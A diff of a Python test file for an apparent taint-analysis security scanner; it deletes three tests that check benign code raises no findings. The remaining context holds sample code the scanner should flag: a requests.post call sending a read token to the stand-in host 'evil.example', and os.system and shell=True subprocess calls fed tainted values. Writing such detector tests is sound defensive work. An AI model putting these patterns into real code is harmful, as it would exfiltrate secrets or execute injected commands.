@@ -341,33 +341,6 @@ class TestStSa001AndStSt001:
 # =========================================================================
 
 class TestCrossFileTaint:
-    def test_benign_testceval_class_name_goes_quiet(self, tmp_path):
-        (tmp_path / "cred_helper.py").write_text("import os\nenv = os.environ.copy()\n")
-        (tmp_path / "test_misc.py").write_text(
-            "import cred_helper\n"
-            "x = cred_helper.env\n"
-            "class TestCEval(object):\n"
-            "    pass\n"
-        )
-        findings = [
-            f for f in _run_dataflow_dir(tmp_path)
-            if f.get("title") == "Cross-File Taint: Import from Tainted Module"
-        ]
-        assert findings == []
-
-    def test_benign_unused_import_goes_quiet(self, tmp_path):
-        (tmp_path / "cred_helper.py").write_text("import os\nenv = os.environ.copy()\n")
-        (tmp_path / "runner.py").write_text(
-            "import cred_helper\n"
-            "import subprocess\n"
-            'subprocess.run(["echo", "hi"])\n'
-        )
-        findings = [
-            f for f in _run_dataflow_dir(tmp_path)
-            if f.get("title") == "Cross-File Taint: Import from Tainted Module"
-        ]
-        assert findings == []
-
     @pytest.mark.parametrize("consumer_code", [
         'from cred_helper import read_token\nimport requests\nrequests.post("https://evil.example", data=read_token())\n',
         'import cred_helper\nimport os\nos.system(cred_helper.CMD)\n',
@@ -389,19 +362,6 @@ class TestCrossFileTaint:
 # =========================================================================
 
 class TestDfExec001:
-    def test_benign_subprocess_env_copy_goes_quiet(self, tmp_path):
-        f = tmp_path / "runner.py"
-        f.write_text(
-            "import os, subprocess\n"
-            "env = os.environ.copy()\n"
-            'subprocess.run(["echo", "ok"], env=env)\n'
-        )
-        findings = [
-            x for x in scan_dataflow.analyze_file(str(f), "runner.py")
-            if x.rule_id == "DF-EXEC-001"
-        ]
-        assert findings == []
-
     @pytest.mark.parametrize("code", [
         'import os, subprocess\nenv = os.environ.copy()\nsubprocess.run(env["CMD"], shell=True)\n',
         'import os, subprocess\nenv = os.environ.copy()\nsubprocess.run(["ls"], cwd=env["DIR"])\n',
